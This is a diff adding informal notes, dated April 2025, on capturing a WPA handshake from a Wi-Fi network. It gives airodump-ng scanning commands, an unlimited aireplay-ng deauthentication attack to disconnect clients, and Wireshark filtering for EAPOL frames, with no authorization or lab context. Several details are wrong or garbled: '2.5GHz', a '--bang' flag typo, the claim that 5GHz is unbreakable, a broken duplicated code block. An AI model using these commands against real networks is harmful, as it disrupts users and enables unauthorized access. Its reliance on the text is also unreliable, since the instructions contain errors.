@@ -1,3 +1,38 @@
+## (new) Apr 21, 2025
+Found a better way, so follow this and forget 5GHz. 5GHz is unbreakable. Target 2.5GHz.
+
+Run this first `--band bg` is for targetting 2.4GHz.
+```sh
+sudo airodump-ng wlan0mon --bang bg
+```
+
+Narrow the channel if you see one that shows more connections than others. Make sure `Data` has to have value, a lot more than 0, and the lower the `PWR` (e.g., pick -23, not -88) is, the better. In this example, we're pinning the channel `11`.
+```sh
+sudo airodump-ng -c 11 -w mytest -d {BSSID_OF_AP} wlan0mon
+```
+
+Then if you see STATIONs, kill it:
+```sh
+sudo aireplay-ng --deauth 0 -a {BSSID_OF_AP} -c {BSSID_OF_CLIENT (STATION)} wlan0mon
+```
+Done. You'll see values for `eapol` in the `cap` file.
+
+Open the file with wireshark then filter the packet using `eapol`by entering it in the filter input. You should see something.
+
+```sh
+wireshark mytest-01.cap
+```
+
+---
+
+
+If you find one, grab the BSSID (MAC address of AP), then run this in a new split window.
+```sh
+```sh
+sudo airodump-ng wlan0mon --bang bg
+```
+
+
 ## Troubleshoot
 
 ```sh
